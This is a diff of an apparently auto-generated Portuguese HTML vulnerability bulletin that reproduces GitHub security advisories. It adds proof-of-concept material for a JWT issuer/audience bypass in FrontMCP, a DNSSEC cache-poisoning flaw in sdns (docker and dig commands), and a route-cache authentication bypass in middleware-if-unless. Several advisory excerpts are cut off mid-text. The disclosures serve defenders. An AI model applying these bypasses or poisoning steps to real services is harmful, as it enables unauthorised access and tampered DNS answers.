@@ -1,4 +1,76 @@
-<!doctype html><html lang='pt-BR'><head><meta charset='utf-8'><meta name='viewport' content='width=device-width,initial-scale=1'><title>Go Safe — Cyber Vulnerabilities</title></head><body style='font-family:Arial,sans-serif;background:#f3f5f8;color:#202b3c;padding:20px'><main style='max-width:1100px;margin:auto;background:white;padding:24px'><h1>Go Safe — Cyber Vulnerabilities</h1><h2>Edição: 001-12-2026</h2><p>Gerado em 11/12/2026 10:29. Janela: 24 horas. Histórico: 2802 registros; retenção: 365 dias.</p><h2>Resumo</h2><ul><li><b>P1 — CRÍTICA: ação imediata:</b> 0</li><li><b>P2 — ALTA: prioridade elevada:</b> 4</li><li><b>P3 — MÉDIA: avaliar e corrigir:</b> 7</li><li><b>P4 — ACOMPANHAMENTO:</b> 30</li><h2 style='color:#e87500'>P2 — ALTA: prioridade elevada</h2><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-133289' rel='noopener noreferrer'>CVE-2026-133289 — Microsoft Security Advisory CVE-2026-133289 - ASP.NET Core Denial of Service Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 20:34</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
+<!doctype html><html lang='pt-BR'><head><meta charset='utf-8'><meta name='viewport' content='width=device-width,initial-scale=1'><title>Go Safe — Cyber Vulnerabilities</title></head><body style='font-family:Arial,sans-serif;background:#f3f5f8;color:#202b3c;padding:20px'><main style='max-width:1100px;margin:auto;background:white;padding:24px'><h1>Go Safe — Cyber Vulnerabilities</h1><h2>Edição: 001-12-2026</h2><p>Gerado em 11/12/2026 17:07. Janela: 24 horas. Histórico: 2807 registros; retenção: 365 dias.</p><h2>Resumo</h2><ul><li><b>P1 — CRÍTICA: ação imediata:</b> 0</li><li><b>P2 — ALTA: prioridade elevada:</b> 7</li><li><b>P3 — MÉDIA: avaliar e corrigir:</b> 6</li><li><b>P4 — ACOMPANHAMENTO:</b> 21</li><h2 style='color:#e87500'>P2 — ALTA: prioridade elevada</h2><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-67532' rel='noopener noreferrer'>CVE-2026-67532 — FrontMCP: Transparent JWT Issuer and Audience Validation Bypass in `@frontmcp/auth` and `@frontmcp/sdk`</a></h3><p><b>Publicação:</b> 11/12/2026 14:53</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 8.1</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
+
+`verifyTransparentToken()` in `@frontmcp/auth` v1.4.0 extracts the `iss` claim from the unverified JWT payload and appends it to the issuer allowlist passed to `jose`&#x27;s `jwtVerify`. This makes the issuer check a tautology — a token&#x27;s own claimed issuer is always accepted — allowing any token signed by a configured JWKS key to authenticate regardless of its actual issuer. Additionally, the `session:verify` flow in `@frontmcp/sdk` performs no `aud` claim validation after a successful transparent-mode verification, enabling cross-service token reuse. Both flaws are remotely exploitable by a low-privileged attacker and together allow complete authentication bypass on any MCP/HTTP route protected by transparent auth mode.
+
+### Details
+
+**Flaw 1 — Issuer validation bypass (`libs/auth/src/jwks/jwks.service.ts:112–118`)**
+
+`verifyTransparentToken()` decodes the JWT payload *before* any cryptographic verification and adds the decoded `iss` claim to the `issuer` array supplied to `jwtVerify`:
+
+```ts
+// libs/auth/src/jwks/jwks.service.ts:112-118
+const draftPayload = decodeJwtPayloadSafe(token);
+const JWKS = createLocalJWKSet(jwks);
+const { payload, protectedHeader } = await jwtVerify(token, JWKS, {
+  issuer: [normalizeIssuer(p.issuerUrl)].concat(
+    (draftPayload?.[&#x27;iss&#x27;] ? [draftPayload[&#x27;iss&#x27;]] : []) as string[],
+  ),
+});
+```
+
+Because `token.iss` is always in the set `{configuredIssuer, token.iss}`, the issuer constraint is trivially satisfied for any token that passes signature verification. An attacker who holds a JWT signed by the JWKS key (e.g. a legitimate token issued to them by the same IdP for a different service) can set an arbitrary `iss` value and have it accepted by the victim service.
+
+**Flaw 2 — Missing audience validation (`libs/sdk/src/auth/flows/session.verify.flow.ts:414–443`)**
+
+After `verifyTransparentToken()` returns `ok: true`, the `session:verify` flow only checks the `scope` claim; the `aud` claim is never validated:
+
+```ts
+// libs/sdk/src/auth/flows/session.verify.flow.ts:414-443
+if (result.ok) {
+  this.state.set({ jwtPayload: result.payload });
+  // Check required scopes (RFC 6750 §3.1) ...
+  ...
+  return;
+}
+```
+
+This means a legitimate token issued for service A (audience `https://service-a.example`) is accepted unchanged by service B.
+
+**Taint data-flow path:**
+
+1. `libs/sdk/src/scope/flows/http.request.flow.ts:209` — HTTP request enters auth gate via `scope.runFlow(&#x27;session:verify&#x27;, { request })`.
+2. `libs/sdk/src/auth/flows/session.verify.flow.ts:209` — attacker-controlled `Authorization` header is read.
+3. `libs/sdk/src/auth/flows/session.verify.flow.ts:225` — bearer token extracted.
+4. `libs/sdk/src/auth/flows/session.verify.flow.ts:392–403` — transparent-mode branch invokes `jwks.verifyTransparentToken()`.
+5. `libs/auth/src/jwks/jwks.service.ts:112–118` — payload `iss` added to issuer allowlist (**sink 1, issuer bypass**).
+6. `libs/sdk/src/auth/flows/session.verify.flow.ts:414–443` — scope checked, `aud` ignored (**sink 2, audience bypass**).
+7. `libs/sdk/src/auth/flows/session.verify.flow.ts:492–499` — `kind: &#x27;authorized&#x27;` returned.
+
+**Recommended patch:**
+
+Remove the `draftPayload`-derived issuer from the allowlist and enforce audience validation in `session:verify`:
+
+```diff
+--- a/libs/auth/src/jwks/jwks.service.ts
++++ b/libs/auth/src/jwks/jwks.service.ts
+-        const draftPayload = decodeJwtPayloadSafe(token);
+         const JWKS = createLocalJWKSet(jwks);
+         const { payload, protectedHeader } = await jwtVerify(token, JWKS, {
+-          issuer: [normalizeIssuer(p.issuerUrl)].concat(
+-            (draftPayload?.[&#x27;iss&#x27;] ? [draftPayload[&#x27;iss&#x27;]] : []) as string[],
+-          ),
++          issuer: normalizeIssuer(p.issuerUrl),
+         });
+```
+
+```diff
+--- a/libs/sdk/src/auth/flows/session.verify.flow.ts
++++ b/libs/sdk/src/auth/flows/session.verify.flow.ts
+     if (result.ok) {
+       this.state.set({ jwtPayload: result.payload });
++      const expectedAudience =
++        (authOption</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Priorizar validação do produto/versão e correção conforme advisory do fabricante.</p><p><b>Hunting:</b> Pesquisar CVE-2026-67532 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-133289' rel='noopener noreferrer'>CVE-2026-133289 — Microsoft Security Advisory CVE-2026-133289 - ASP.NET Core Denial of Service Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 20:34</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
 
 Microsoft is releasing this security advisory to provide information about a vulnerability in ASP.NET Core. This advisory provides guidance on updating affected applications and components.
 
@@ -52,8 +124,7 @@ Package | Affected version | Patched version
 [Microsoft.AspNetCore.App.Runtime.linux-arm64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-arm64) | = 11.0.0 | 11.0.1
 [Microsoft.AspNetCore.App.Runtime.linux-musl-arm](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-musl-arm) | = 11.0.0 | 11.0.1
 [Microsoft.AspNetCore.App.Runtime.linux-musl-arm64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.Runtime.linux-musl-arm64) | = 11.0.0 | 11.0.1
-[Microsoft.AspNetCore.App.Runtime.linux-musl-x64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Priorizar validação do produto/versão e correção conforme advisory do fabricante.</p><p><b>Hunting:</b> Pesquisar CVE-2026-133289 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-133290' rel='noopener noreferrer'>CVE-2026-133290 — Microsoft Security Advisory CVE-2026-133290 - ASP.NET Core Elevation of Privilege Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 21:06</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
+[Microsoft.AspNetCore.App.Runtime.linux-musl-x64](https://www.nuget.org/packages/Microsoft.AspNetCore.App.</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Priorizar validação do produto/versão e correção conforme advisory do fabricante.</p><p><b>Hunting:</b> Pesquisar CVE-2026-133289 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-133290' rel='noopener noreferrer'>CVE-2026-133290 — Microsoft Security Advisory CVE-2026-133290 - ASP.NET Core Elevation of Privilege Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 21:06</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
 
 Microsoft is releasing this security advisory to provide information about a vulnerability in ASP.NET Core. This advisory provides guidance on updating affected applications and components.
 
@@ -116,8 +187,7 @@ Install the applicable runtime or update each independently referenced package t
 
 ### Reporting Security Issues
 
-If you have found a potential security issue in a supported version of .NET, please report it to the Microsoft Security Response Center (MSRC) via the [MSRC Researcher Portal](https://msrc.microsoft.com/report/vulnerability/new). Further information can be found in the MSRC [Report an Issue FAQ](https://www.microsof</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Priorizar validação do produto/versão e correção conforme advisory do fabricante.</p><p><b>Hunting:</b> Pesquisar CVE-2026-133290 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-136570' rel='noopener noreferrer'>CVE-2026-136570 — Microsoft Security Advisory CVE-2026-136570 - .NET Denial of Service Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 21:19</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
+If you have found a potential security issue in a supported version of .NET, please report it to the Microsoft Security Response Center (MSRC) via the [MSRC Researcher Portal](https://msrc.microsoft.com/report/vulnerability/new). Further information can be found in the MSRC [Report an Issue FAQ](https://www.microsof</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Priorizar validação do produto/versão e correção conforme advisory do fabricante.</p><p><b>Hunting:</b> Pesquisar CVE-2026-133290 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-136570' rel='noopener noreferrer'>CVE-2026-136570 — Microsoft Security Advisory CVE-2026-136570 - .NET Denial of Service Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 21:19</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
 
 Microsoft is releasing this security advisory to provide information about a vulnerability in .NET. This advisory provides guidance on updating affected applications and components.
 
@@ -172,8 +242,79 @@ Package | Affected version | Patched version
 [Microsoft.NETCore.App.Runtime.linux-musl-arm](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.linux-musl-arm) | = 11.0.0 | 11.0.1
 [Microsoft.NETCore.App.Runtime.linux-musl-arm64](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.linux-musl-arm64) | = 11.0.0 | 11.0.1
 [Microsoft.NETCore.App.Runtime.linux-musl-x64](https://www.nuget.org/packages/Microsoft.NETCore.App.Runtime.linux-musl-x64) | = 11.0.0 | 11.0.1
-[Microsoft.NETCore.App.Runtime.linux-x64](https://www.nuget.org/packages/Microsoft.NETCore.App.</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Priorizar validação do produto/versão e correção conforme advisory do fabricante.</p><p><b>Hunting:</b> Pesquisar CVE-2026-136570 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-133284' rel='noopener noreferrer'>CVE-2026-133284 — Microsoft Security Advisory CVE-2026-133284 - .NET Security Feature Bypass Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 21:16</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.4</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
+[Microsoft.NETCore.App.Runtime.linux-x64](https://www.nuget.org/packages/Microsoft.NETCore.App.</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Priorizar validação do produto/versão e correção conforme advisory do fabricante.</p><p><b>Hunting:</b> Pesquisar CVE-2026-136570 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85998' rel='noopener noreferrer'>CVE-2026-85998 — sdns: CD-bit query poisons shared cache - Bogus records served to validating (CD=0) clients</a></h3><p><b>Publicação:</b> 11/12/2026 14:58</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.5</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
+
+A validating sdns instance (dnssec = &quot;on&quot;) does not isolate the DNSSEC validation state of cached data across the CD (Checking Disabled) bit. A single query with CD=1 for a Bogus (validation-failing) name causes sdns to cache the unvalidated answer and then serve it as NOERROR to subsequent CD=0 queries — which, per DNSSEC, must receive SERVFAIL.
+
+The effect is a DNSSEC downgrade / cache-poisoning primitive: on any resolver shared by more than one client, a client that sends CD=1 (or an attacker able to send queries to the resolver) can suppress DNSSEC validation for other clients who did not ask for it.
+
+### Affected version
+
+- Confirmed on sdns 1.7.2 (tested via the c1982/sdns:1.7.2 image).
+
+### PoC
+
+Minimal validating config sdns.conf:
+
+```
+bind = &quot;:53&quot;
+dnssec = &quot;on&quot;
+# root trust anchors auto-bootstrap on first start
+```
+
+Start a fresh instance (cold cache):
+```
+docker run --rm -d --name sdns \
+-p 127.0.0.1:1053:53/udp -p 127.0.0.1:1053:53/tcp \
+-v &quot;$PWD/sdns.conf:/sdns.conf:ro&quot; c1982/sdns:1.7.2
+sleep 6   # let trust anchors bootstrap
+```
+
+Test domain: dnssec-failed.org (Verisign&#x27;s deliberately-Bogus DNSSEC test zone; brokendnssec.net reproduces identically).
+
+Baseline — cold cache, CD=0 (proves sdns validates):
+```
+dig @127.0.0.1 -p 1053 dnssec-failed.org A +noall +comment
+# → status: SERVFAIL      ✅ correctly rejects Bogus
+```
+
+Poisoning — fresh cold cache, CD=1 first, then CD=0:
+```
+# recreate the container to guarantee a cold cache, then:
+dig @127.0.0.1 -p 1053 dnssec-failed.org A +cd  +noall +comment   # attacker/opt-out query
+# → status: NOERROR       (expected: CD=1 suppresses SERVFAIL for THIS client)
+
+dig @127.0.0.1 -p 1053 dnssec-failed.org A       +noall +comment   # victim, validating
+# → status: NOERROR       ❌ BUG: must be SERVFAIL
+```
+
+## Expected vs actual
+
+| Query (same cold cache) | Expected | sdns 1.7.2 actual |
+|---|---|---|
+| CD=0, Bogus name | SERVFAIL | SERVFAIL ✅ |
+| CD=1, Bogus name (poison) | NOERROR (answer returned to this client) | NOERROR ✅ |
+| CD=0, Bogus name (victim, after CD=1) | **SERVFAIL** | **NOERROR** ❌ |
+
+The victim&#x27;s answer is served from cache (countdown TTL, no re-validation).
+
+## Comparison — Knot Resolver 6.4.0 (correct behavior)
+
+Identical procedure, same test domains:
+
+| Query | Knot 6.4.0 |
+|---|---|
+| CD=1 (poison) | NOERROR (answer to the CD client) |
+| CD=0 (victim) | **SERVFAIL** ✅ |
+
+
+Knot validates regardless of CD, stores the Bogus verdict with the cache entry, returns the data only to the CD client, and still SERVFAILs validating clients. That&#x27;s the target behavior.
+
+
+### Impact
+- Security impact: defeats DNSSEC validation for validating clients. A Bogus answer (e.g. forged/tampered records that fail validation) accepted via CD=1 becomes cached and is then handed to CD=0 clients as if valid.
+- Preconditions: the ability to send queries to the resolver (any client of a shared/open resolver), and a target name that is Bogus. No on-path position beyond being a client of the resolver is required.
+- Roughly High in shared-resolver deployments; I&#x27;d suggest something like CVSS:3.1 AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N (integrity of DNS answers for third-party clients), adjust to your model.</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Priorizar validação do produto/versão e correção conforme advisory do fabricante.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85998 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-133284' rel='noopener noreferrer'>CVE-2026-133284 — Microsoft Security Advisory CVE-2026-133284 - .NET Security Feature Bypass Vulnerability</a></h3><p><b>Publicação:</b> 10/12/2026 21:16</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.4</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Executive summary
 
 Microsoft is releasing this security advisory to provide information about a vulnerability in .NET. This advisory provides guidance on updating affected applications and components.
 
@@ -238,8 +379,92 @@ Install the applicable runtime or update each independently referenced package t
 
 If you have found a potential security issue in a supported version of .NET, please report it to the Microsoft Security Response Center (MSRC) via the [MSRC Researcher Portal](https://msrc.microsoft.com/report/vulnerability/new). Further information can be found in the MSRC [Report an Issue FAQ](https://www.microsoft.com/msrc/faqs-report-an-issue).
 
-Security reports made through MSRC may qua</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Priorizar validação do produto/versão e correção conforme advisory do fabricante.</p><p><b>Hunting:</b> Pesquisar CVE-2026-133284 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><h2 style='color:#a87900'>P3 — MÉDIA: avaliar e corrigir</h2><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-63631' rel='noopener noreferrer'>CVE-2026-63631 — Kubeflow Model Registry allows cross-tenant access through an overly broad Istio authorization policy</a></h3><p><b>Publicação:</b> 10/12/2026 21:34</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 9.9</p><p><b>Severidade:</b> CRITICAL</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Summary
+Security reports made through MSRC may qua</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Priorizar validação do produto/versão e correção conforme advisory do fabricante.</p><p><b>Hunting:</b> Pesquisar CVE-2026-133284 em Windows Event Logs, Defender, AD e eventos PowerShell/autenticação.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85710' rel='noopener noreferrer'>CVE-2026-85710 — middleware-if-unless: Route Cache Collision Enables Authentication Middleware Bypass</a></h3><p><b>Publicação:</b> 11/12/2026 14:59</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 7.4</p><p><b>Severidade:</b> HIGH</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Summary
+
+The `fastHashEndpoints()` function in `middleware-if-unless` v1.6.0 (`index.js:20–34`) computes router cache keys using only the endpoint array&#x27;s length, first element, and last element. Two arrays that share the same length, first, and last endpoints but differ in any middle element produce an identical cache key. When a consuming application calls `auth.unless()` twice under the same factory instance with such colliding arrays, the second call retrieves the stale router built for the first call. In the `unless` mode this causes the middleware wrapper to invoke `next()` instead of the protected middleware for routes that should be guarded, achieving a full authentication bypass over the network without any credentials.
+
+### Details
+
+**Vulnerable function — `index.js:20–34`**
+
+```js
+function fastHashEndpoints (endpoints) {
+  if (!Array.isArray(endpoints) || endpoints.length === 0) return &#x27;&#x27;
+
+  let hash = endpoints.length.toString()
+  const first = endpoints[0]
+  const last = endpoints[endpoints.length - 1]
+
+  hash += &#x27;|&#x27; + (typeof first === &#x27;string&#x27; ? first : (first.url || &#x27;&#x27;) + (first.methods ? first.methods.join(&#x27;,&#x27;) : &#x27;&#x27;))
+  hash += &#x27;|&#x27; + (typeof last === &#x27;string&#x27; ? last : (last.url || &#x27;&#x27;) + (last.methods ? last.methods.join(&#x27;,&#x27;) : &#x27;&#x27;))
+
+  return hash
+}
+```
+
+The function produces the string `&quot;3|/health|/status&quot;` for both `[&#x27;/health&#x27;, &#x27;/admin&#x27;, &#x27;/status&#x27;]` and `[&#x27;/health&#x27;, &#x27;/public&#x27;, &#x27;/status&#x27;]`, colliding on the middle element.
+
+**Cache lookup and stale router reuse — `index.js:91–92` and `index.js:112`**
+
+```js
+const cacheKey = fastHashEndpoints(endpoints)
+router = cache.get(cacheKey)          // returns stale router on collision
+// ...
+cache.set(cacheKey, router)           // overwrites with stale value; second caller never builds its own router
+```
+
+**Route evaluation against the wrong router — `index.js:132`**
+
+```js
+shouldExecute = router.lookup(req, res)
+```
+
+When the cache key collides, `router` was built for the first endpoint array (which listed `/admin` as an exclusion). `router.lookup()` therefore returns a positive match for `GET /admin`, making `shouldExecute = true`.
+
+**Authentication middleware bypass — `index.js:137–141`**
+
+```js
+if ((isIff &amp;&amp; shouldExecute) || (!isIff &amp;&amp; !shouldExecute)) {
+  return middleware(req, res, next)
+}
+return next()     // &lt;- reached for /admin in the second unless() context
+```
+
+Because `!isIff` (unless mode) and `!shouldExecute` is `false` (stale match is true), the branch resolves to `next()`, skipping the authentication middleware entirely. An unauthenticated request to `/admin` returns HTTP 200 instead of 401.
+
+**Data flow summary**
+
+| Step | Location | Description |
+|------|----------|-------------|
+| 1 | `index.js:154–155` | `middleware.unless(options)` forwards route options into `exec()` |
+| 2 | `index.js:80` | `endpoints` is taken from caller-supplied options |
+| 3 | `index.js:20–33` | `fastHashEndpoints()` computes a collision-prone cache key |
+| 4 | `index.js:91–92` | `cache.get(cacheKey)` returns a stale router for the colliding key |
+| 5 | `index.js:132` | `router.lookup(req, res)` evaluates `req.url` against the wrong router |
+| 6 | `index.js:137–141` | Stale positive match causes `next()` instead of the protected middleware |
+
+### PoC
+
+**Prerequisites**
+
+- Docker installed on the host.
+- The repository cloned with the vulnerable `middleware-if-unless` v1.6.0 source in `repo/` relative to the project root.
+
+**Step 1 — Build the Docker image**
+
+```bash
+docker build -f vuln-001/Dockerfile -t vuln001-middleware-if-unless .
+```
+
+The `Dockerfile` uses `node:22-slim`, installs production dependencies from the repo, and starts `server.js`, which registers the following colliding unless calls:
+
+```js
+// server.js (inside the container)
+// Prime cache: hash key = &quot;3|/health|/status&quot;
+auth.unless([&#x27;/health&#x27;, &#x27;/admin&#x27;, &#x27;/status&#x27;])
+
+// Intended policy: only /health, /public, /status excluded from auth.
+// Same cache key — stale router (with /admin excluded) is returne</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Priorizar validação do produto/versão e correção conforme advisory do fabricante.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85710 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><h2 style='color:#a87900'>P3 — MÉDIA: avaliar e corrigir</h2><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-63631' rel='noopener noreferrer'>CVE-2026-63631 — Kubeflow Model Registry allows cross-tenant access through an overly broad Istio authorization policy</a></h3><p><b>Publicação:</b> 10/12/2026 21:34</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>CVSS:</b> 9.9</p><p><b>Severidade:</b> CRITICAL</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Summary
 
 The Kubeflow Model Registry core REST server performs no authentication or authorization of its own. It never reads the caller identity; the only Authorization reference anywhere in the server is a CORS allowlist. Tenancy is meant to be enforced by deploying one Model Registry per profile namespace and by the Istio AuthorizationPolicy shipped in options/istio. That policy contains a rule that allows any request carrying a non-empty Authorization header as long as it does not also carry a kubeflow-userid header, with no constraint on the caller principal or source namespace, and the project ships no RequestAuthentication to validate the token. Because Istio ALLOW policies are additive, this rule widens access past the per-namespace owner-only baseline: any pod in any namespace can present its own ServiceAccount token, omit the kubeflow-userid header, and reach another tenant&#x27;s Model Registry to read, modify, and remove its registered models, versions, and artifacts. I confirmed the full cross-tenant read, tamper, and removal on a live mesh.
 
@@ -263,8 +488,7 @@ Mechanism (Tier 1), against a workload labeled component: model-registry-server 
 
 ```
 CASE 1  own bearer token, no kubeflow-userid   -&gt; HTTP 200   (allowed, cross-tenant)
-CASE 2  bearer token + kubeflow-userid header   -&gt; HTTP 403   (denied, sp</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
